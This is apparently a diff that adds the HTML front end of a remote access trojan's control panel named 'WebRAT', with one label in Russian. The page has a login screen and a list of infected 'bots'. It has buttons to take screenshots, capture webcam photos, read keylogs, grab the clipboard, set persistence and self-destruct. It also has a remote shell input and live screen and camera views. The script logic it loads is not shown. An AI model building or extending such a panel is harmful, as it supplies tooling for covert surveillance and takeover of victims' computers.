@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>WebRAT Panel</title>
+<link rel="stylesheet" href="./style.css">
+</head>
+<body>
+
+<div id="login" class="screen">
+  <div class="card">
+    <h1>WebRAT</h1>
+    <input id="user" placeholder="username" value="admin">
+    <input id="pass" type="password" placeholder="password">
+    <button id="btn-login">Login</button>
+    <div id="login-err" class="err"></div>
+  </div>
+</div>
+
+<div id="app" class="screen hidden">
+  <header>
+    <span class="logo">WebRAT</span>
+    <span id="who"></span>
+    <button id="btn-logout">Logout</button>
+  </header>
+
+  <main>
+    <aside>
+      <h2>Bots <span id="bot-count"></span></h2>
+      <div id="bots"></div>
+    </aside>
+
+    <section>
+      <div id="bot-info">выбери бота</div>
+
+      <div id="controls">
+        <button data-cmd="sysinfo">sysinfo</button>
+        <button data-cmd="screenshot">screenshot</button>
+        <button data-cmd="webcam_photo">webcam</button>
+        <button data-cmd="keylog_read">keylog</button>
+        <button data-cmd="process_list">procs</button>
+        <button data-cmd="clipboard_get">clipboard</button>
+        <button data-cmd="persist_all">persist</button>
+        <button data-cmd="selfdestruct">selfdestruct</button>
+      </div>
+
+      <div id="cmd-input">
+        <input id="shell-in" placeholder="shell command...">
+        <button id="btn-shell">run</button>
+      </div>
+
+      <div id="logs"></div>
+
+      <div id="live">
+        <img id="live-screen" alt="">
+        <img id="live-camera" alt="">
+      </div>
+    </section>
+  </main>
+</div>
+
+<script src="./app.js"></script>
+</body>
+</html>
